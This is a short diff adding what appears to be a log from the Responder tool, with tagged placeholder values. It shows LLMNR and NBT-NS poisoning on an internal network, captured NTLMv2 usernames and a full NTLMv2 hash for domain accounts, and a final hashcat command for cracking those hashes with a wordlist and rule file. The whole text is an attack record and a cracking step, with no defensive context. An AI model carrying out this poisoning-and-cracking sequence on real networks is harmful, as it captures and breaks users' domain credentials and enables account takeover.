@@ -1,0 +1,10 @@
+[+] Listening for events...
+[*] [LLMNR]  Poisoned answer sent to [[ipv4:10.52.8.140]] for name [[hostname:filer2]]
+[SMB] NTLMv2-SSP Client   : [[ipv4:10.52.8.140]]
+[SMB] NTLMv2-SSP Username : [[ad_account:TARNWALD\v.lindmoser]]
+[SMB] NTLMv2-SSP Hash     : [[hash:v.lindmoser::TARNWALD:4b1f6a2c9d3e8f70:9C1185A5C5E9FC54612808977EE8F548:0101000000000000C0653150DE09D2018A1B2C3D4E5F6071000000000200080054004100520001]]
+[*] [NBT-NS] Poisoned answer sent to [[ipv4:10.52.8.151]] for name [[domain:TARNWALD]] (service: Domain Controller)
+[HTTP] NTLMv2 Client   : [[ipv6:fd52:8:0:1::8c]]
+[HTTP] NTLMv2 Username : [[ad_account:TARNWALD\j.osterrieder]]
+[*] Skipping previously captured hash for [[ad_account:TARNWALD\v.lindmoser]]
+hashcat -m 5600 hashes.txt rockyou.txt -r best64.rule
